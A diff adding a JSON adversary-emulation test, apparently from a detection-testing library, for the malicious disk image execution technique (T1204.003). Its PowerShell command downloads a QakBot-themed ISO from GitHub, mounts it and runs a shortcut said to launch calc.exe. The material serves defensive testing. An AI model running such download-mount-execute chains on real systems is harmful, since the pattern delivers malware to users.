@@ -1,0 +1,13 @@
+{
+  "ID": "T1204.003",
+  "Title": "User Execution: Malicious Image",
+  "Description": "This technique covers adversaries tricking a user into mounting and executing content from a malicious disk image file, such as an ISO, to gain code execution on the system.",
+  "atomic_tests": [
+    {
+      "title": "Malicious Execution from Mounted ISO Image",
+      "auto_generated_guid": "e9795c8d-42aa-4ed4-ad80-551ed793d006",
+      "description": "Downloads a malicious ISO file, mounts it, and executes a shortcut from the mounted volume to launch calc.exe.",
+      "command": "IEX (iwr \"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.003/src/qbot-test.iso\" -OutFile \"$env:TEMP\\qbot-test.iso\")\nMount-DiskImage -ImagePath \"$env:TEMP\\qbot-test.iso\"\n$mountedpath = (Get-DiskImage -ImagePath \"$env:TEMP\\qbot-test.iso\" | Get-Volume).DriveLetter\n$finalpath = $mountedpath + \":\\\"\ncd $finalpath\n.\\calc.exe.lnk"
+    }
+  ]
+}
